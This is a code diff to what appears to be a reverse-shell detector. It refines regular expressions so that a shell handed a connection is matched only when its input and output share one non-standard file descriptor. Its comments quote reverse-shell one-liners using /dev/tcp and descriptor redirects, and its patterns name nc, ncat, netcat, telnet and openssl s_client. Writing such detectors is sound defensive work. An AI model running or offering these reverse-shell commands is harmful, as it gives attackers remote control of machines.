@@ -87,9 +87,16 @@ _OPTIONS: Final = r"(?:[ \t]++-[A-Za-z]++){0,3}"
 _SOCKET_DEVICE: Final = r"/dev/(?:tcp|udp)/"
 # a redirect operator with a file descriptor before it: `>&`, `&>`, `<>`, `0<`, `5<>`
 _REDIRECT: Final = r"[0-9]{0,3}[<>&]{1,3}"
-# stdin from a descriptor and stdout to one, how a shell is handed a connection (`<&3 >&3`)
-_FROM_DESCRIPTOR: Final = r"[0-9]?<&[0-9%][0-9a-z]*+"
-_TO_DESCRIPTOR: Final = r"[0-9]?>&[0-9%][0-9a-z]*+"
+# the descriptor of a connection: digits, or `%d` (a format that the script fills in), and not one
+# of the three streams that every process has (0, 1, 2), because a shell whose input is its own
+# input is connected to nothing. The run of letters and digits is possessive; the lookahead inside
+# the first one keeps `10` and `20` apart from `1` and `2`
+_CONNECTION: Final = r"(?![012](?![0-9a-z]))[0-9%][0-9a-z]*+"
+# stdin from a descriptor and stdout to the SAME one, how a shell is handed a connection
+# (`<&3 >&3`): the back-reference makes the two one, and the lookahead after it keeps `3` apart
+# from `33`
+_FROM_DESCRIPTOR: Final = r"[0-9]?<&(?P<connection>" + _CONNECTION + r")"
+_TO_DESCRIPTOR: Final = r"[0-9]?>&(?P=connection)(?![0-9a-z])"
 # the program that nc is told to run: a shell by name or path, quoted or not, or a Windows shell
 _NC_PROGRAM: Final = (
     r"[\"']?(?:[\w.-]*+/)*+(?:"
@@ -106,7 +113,8 @@ _CONNECTOR: Final = _NAME_START + r"(?:nc|ncat|netcat|telnet|openssl[ \t]++s_cli
 REVERSE_SHELL: Final = (
     # 0: a shell whose streams are a socket device: `bash -i >& /dev/tcp/H/P 0>&1`
     _SHELL + _OPTIONS + r"[ \t]++" + _REDIRECT + r"[ \t]*+" + _SOCKET_DEVICE,
-    # 1: a shell whose input and output are one descriptor: `sh -i <&3 >&3 2>&3`
+    # 1: a shell whose input and output are the same descriptor, which is not a standard stream:
+    # `sh -i <&3 >&3 2>&3`
     _SHELL + _OPTIONS + r"[ \t]++" + _FROM_DESCRIPTOR + r"[ \t]++" + _TO_DESCRIPTOR,
     # 2: a descriptor opened on a socket device with exec, then a shell on it or a loop that runs
     # what it reads: `exec 5<>/dev/tcp/H/P; ... do $line 2>&5 >&5; done`
